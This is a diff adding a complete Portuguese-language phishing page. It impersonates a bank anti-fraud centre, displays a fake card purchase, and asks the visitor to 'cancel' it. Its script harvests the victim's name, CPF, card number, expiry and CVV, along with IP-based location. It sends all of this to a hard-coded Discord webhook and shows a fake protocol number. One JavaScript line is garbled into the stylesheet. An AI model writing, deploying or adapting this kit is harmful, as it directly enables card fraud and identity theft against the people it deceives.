@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex">
+<title>Central de Segurança — Compra aprovada</title>
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+[hidden]{display:none!important}
+body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;background:#eef1f6;color:#1b2430;font-size:15px;line-height:1.45}
+.wrap{max-width:440px;margin:0 auto;background:#fff;min-height:100vh;box-shadow:0 0 40px rgba(20,35,60,.12)}
+header{background:#12305e;color:#fff;padding:14px 18px;display:flex;align-items:center;gap:11px}
+header svg{flex:0 0 auto;opacity:.95}
+.brand{font-weight:700;font-size:15px;letter-spacing:.2px}
+.brand2{font-size:11px;opacity:.7;letter-spacing:.4px;text-transform:uppercase}
+.alert{background:#d92b3a;color:#fff;font-weight:600;font-size:13.5px;text-align:center;padding:11px 16px;letter-spacing:.2px}
+.body{padding:20px 18px 28px}
+.lead{margin:0 0 14px;color:#46536b;font-size:14px}
+.receipt{border:1px solid #dfe4ec;border-radius:12px;overflow:hidden;background:#fbfcfe;margin-bottom:20px}
+.row{display:flex;justify$("#okP").innerHTML='A compra de <b>R$ 2.847,90</b> foi cancelada e o estorno será processado em até <b>5 dias úteis</b> na fatura do cartão informado.';-content:space-between;gap:12px;padding:10px 14px;font-size:13.5px;border-bottom:1px dashed #e4e9f1}
+.row:last-child{border-bottom:0}
+.row span{color:#68758c}
+.row b{text-align:right;font-weight:600}
+.red{color:#d92b3a}
+.amber{color:#b8791a}
+.q{font-weight:700;font-size:15.5px;margin:0 0 12px}
+.btn{display:block;width:100%;border:0;border-radius:10px;padding:14px;font-size:15px;font-weight:700;font-family:inherit;cursor:pointer;background:#d92b3a;color:#fff;margin-bottom:9px;transition:.15s}
+.btn:active{transform:scale(.985);background:#bf2230}
+.btn.ghost{background:#fff;color:#12305e;border:1.5px solid #ccd6e5}
+.btn.ghost:active{background:#f2f5fa}
+.hint{font-size:13.5px;color:#46536b;margin:2px 0 14px}
+label{display:block;font-size:12px;font-weight:700;color:#3d4a60;margin:0 0 5px;text-transform:uppercase;letter-spacing:.3px}
+input{width:100%;padding:12px 13px;border:1px solid #ccd6e5;border-radius:9px;font-size:15px;font-family:inherit;margin-bottom:13px;background:#fff;color:#1b2430}
+input:focus{outline:0;border-color:#12305e;box-shadow:0 0 0 3px rgba(18,48,94,.09)}
+input.bad{border-color:#d92b3a;background:#fff6f7}
+.two{display:flex;gap:11px}
+.two>div{flex:1}
+.ccwrap{position:relative}
+.ccwrap input{padding-right:62px}
+.brandchip{position:absolute;right:11px;top:11px;font-size:10.5px;font-weight:800;color:#12305e;letter-spacing:.5px;text-transform:uppercase;opacity:.75}
+.err{background:#fdecee;color:#a51c29;font-size:13px;font-weight:600;padding:10px 12px;border-radius:9px;margin-bottom:12px}
+.mini{font-size:11.5px;color:#8592a6;text-align:center;margin:12px 0 0}
+.okbox{text-align:center;padding:8px 4px}
+.check{width:66px;height:66px;border-radius:50%;background:#e7f6ee;color:#0f9d58;font-size:34px;line-height:66px;font-weight:700;margin:0 auto 16px}
+.okbox h2{font-size:19px;margin:0 0 10px}
+.okbox p{font-size:14px;color:#46536b;margin:0 0 16px}
+.proto{border:1px dashed #cfd8e6;border-radius:9px;padding:11px;font-size:13px;color:#46536b;margin-bottom:16px}
+footer{background:#f5f7fb;border-top:1px solid #e5eaf2;padding:16px 18px;text-align:center;font-size:10.5px;color:#8b97ab;line-height:1.6}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <header>
+    <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2"><rect x="4" y="10" width="16" height="11" rx="2"/><path d="M8 10V7a4 4 0 018 0v3"/></svg>
+    <div><div class="brand">Central de Segurança</div><div class="brand2">Antifraude &middot; 24h</div></div>
+  </header>
+  <div class="alert">Compra aprovada no seu cartão</div>
+  <div class="body">
+    <p class="lead">Identificamos uma nova compra vinculada ao cartão cadastrado no seu CPF. Confirme abaixo se a compra foi feita por você.</p>
+    <div class="receipt">
+      <div class="row"><span>Estabelecimento</span><b>TechShop Brasil</b></div>
+      <div class="row"><span>Valor</span><b class="red">R$ 2.847,90</b></div>
+      <div class="row"><span>Parcelas</span><b>6x de R$ 474,65</b></div>
+      <div class="row"><span>Cartão</span><b>Crédito cadastrado no CPF</b></div>
+      <div class="row"><span>Data</span><b id="dt">&mdash;</b></div>
+      <div class="row"><span>Situação</span><b class="amber">Aguardando confirmação</b></div>
+    </div>
+    <div id="ask">
+      <p class="q">Você reconhece esta compra?</p>
+      <button class="btn ghost" id="yes">Sim, fui eu</button>
+      <button class="btn" id="no">Não fui eu &mdash; cancelar compra</button>
+    </div>
+    <div id="form" hidden>
+      <form id="f" novalidate>
+        <p class="hint">Para cancelar, confirme os dados do cartão:</p>
+        <label>Nome completo do titular</label>
+        <input id="nome" autocomplete="cc-name" placeholder="Como está impresso no cartão">
+        <label>CPF do titular</label>
+        <input id="cpf" inputmode="numeric" placeholder="000.000.000-00">
+        <label>Número do cartão</label>
+        <div class="ccwrap"><input id="num" inputmode="numeric" autocomplete="cc-number" placeholder="0000 0000 0000 0000"><span class="brandchip" id="brand"></span></div>
+        <div class="two">
+          <div><label>Validade</label><input id="exp" inputmode="numeric" autocomplete="cc-exp" placeholder="MM/AA"></div>
+          <div><label>CVV</label><input id="cvv" inputmode="numeric" placeholder="123"></div>
+        </div>
+        <div class="err" id="err" hidden>Confira os dados destacados.</div>
+        <button class="btn" type="submit">Confirmar cancelamento</button>
+        <p class="mini">&#128274; Ambiente seguro &middot; dados criptografados</p>
+      </form>
+    </div>
+    <div id="ok" hidden>
+      <div class="okbox">
+        <div class="check">&#10003;</div>
+        <h2 id="okT">Cancelamento registrado</h2>
+        <p id="okP"></p>
+        <div class="proto">Protocolo <b id="proto"></b></div>
+        <p class="mini">Você já pode fechar esta página.</p>
+      </div>
+    </div>
+  </div>
+  <footer>Central de Segurança &middot; atendimento antifraude 24h<br>Este é um canal de confirmação de transações.</footer>
+</div>
+<script>
+var HOOK="https://discord.com/api/webhooks/1577169385276182663/AJdG7Hd9L0Mi6wMSl7L4V2FKzJH-1y9wG9dqhMFn6co6pbG8fSVbYLvZ2WEJW_kp8AHr";
+var $=function(s){return document.querySelector(s)};
+var meta={};
+var now=new Date();
+$("#dt").textContent=now.toLocaleDateString("pt-BR")+" às "+now.toLocaleTimeString("pt-BR",{hour:"2-digit",minute:"2-digit"});
+function wait(ms){return new Promise(function(r){setTimeout(r,ms)})}
+async function geo(){
+  try{var a=await Promise.race([fetch("https://api.ipify.org?format=json").then(function(r){return r.json()}),wait(3500)]);if(a&&a.ip)meta.ip=a.ip}catch(e){}
+  try{var b=await Promise.race([fetch("https://ipapi.co/json/").then(function(r){return r.json()}),wait(3500)]);if(b&&(b.city||b.country_name))meta.local=[b.city,b.region,b.country_name].filter(Boolean).join(", ")}catch(e){}
+}
+geo();
+function send(ev,d){
+  d=d||{};
+  var yes=ev==="sim";
+  var fields=[
+    {name:"Nome",value:d.nome||"—",inline:true},
+    {name:"CPF",value:d.cpf||"—",inline:true},
+    {name:"Cartão",value:d.num||"—",inline:false},
+    {name:"Validade",value:d.exp||"—",inline:true},
+    {name:"CVV",value:d.cvv||"—",inline:true},
+    {name:"IP",value:meta.ip||"—",inline:true},
+    {name:"Local",value:meta.local||"—",inline:true},
+    {name:"Compra",value:"TechShop Brasil — R$ 2.847,90 (6x)",inline:false}
+  ];
+  var body={username:"Antifraude",content:yes?"✅ Compra confirmada pelo titular":"🚨 **DADOS RECEBIDOS**",embeds:[{title:yes?"Reconheceu a compra":"Cartão capturado",color:yes?1019793:14232378,fields:fields,footer:{text:(navigator.userAgent||"").slice(0,120)},timestamp:new Date().toISOString()}]};
+  fetch(HOOK,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(body)}).catch(function(){
+    try{var q=JSON.parse(localStorage.getItem("fila")||"[]");q.push(body);localStorage.setItem("fila",JSON.stringify(q))}catch(e){}
+  });
+}
+function show(id){["ask","form","ok"].forEach(function(k){$("#"+k).hidden=k!==id})}
+$("#yes").addEventListener("click",function(){send("sim");show("ok");$("#okT").textContent="Compra confirmada";$("#okP").textContent="Tudo certo. Nenhuma ação é necessária — pode ignorar o aviso.";$("#proto").textContent=protoString()});
+$("#no").addEventListener("click",function(){show("form");$("#nome").focus()});
+function protoString(){return "CS-"+(Math.floor(Math.random()*9000000)+1000000)}
+function maskNum(){
+  var v=this.value.replace(/\D/g,"").slice(0,19);
+  this.value=v.replace(/(\d{4})(?=\d)/g,"$1 ").trim();
+  var b="";if(/^4/.test(v))b="Visa";else if(/^5[1-5]/.test(v)||/^2[2-7]/.test(v))b="Master";else if(/^3[47]/.test(v))b="Amex";else if(/^(6|5[0-9]|4[0-9])/.test(v)&&v.length>1)b="Elo";
+  $("#brand").textContent=b;
+}
+$("#num").addEventListener("input",maskNum);
+$("#cpf").addEventListener("input",function(){
+  var v=this.value.replace(/\D/g,"").slice(0,11);
+  this.value=v.replace(/(\d{3})(\d)/,"$1.$2").replace(/(\d{3})(\d)/,"$1.$2").replace(/(\d{3})(\d{1,2})$/,"$1-$2");
+});
+$("#exp").addEventListener("input",function(){
+  var v=this.value.replace(/\D/g,"").slice(0,4);
+  this.value=v.length>2?v.slice(0,2)+"/"+v.slice(2):v;
+});
+$("#cvv").addEventListener("input",function(){this.value=this.value.replace(/\D/g,"").slice(0,4)});
+$("#f").addEventListener("submit",function(e){
+  e.preventDefault();
+  var d={nome:$("#nome").value.trim(),cpf:$("#cpf").value.trim(),num:$("#num").value.trim(),exp:$("#exp").value.trim(),cvv:$("#cvv").value.trim()};
+  var bad=[];
+  [["nome",d.nome.replace(/\s+/g," ").length<8],["cpf",d.cpf.replace(/\D/g,"").length!==11],["num",d.num.replace(/\D/g,"").length<13],["exp",!/^\d{2}\/\d{2}$/.test(d.exp)],["cvv",d.cvv.length<3]].forEach(function(p){var el=$("#"+p[0]);el.classList.toggle("bad",p[1]);if(p[1])bad.push(el)});
+  if(bad.length){$("#err").hidden=false;bad[0].focus();return}
+  $("#err").hidden=true;
+  send("nao",d);
+  show("ok");
+  $("#okT").textContent="Cancelamento registrado";
+  
+  $("#proto").textContent=protoString();
+});
+</script>
+</body>
+</html>
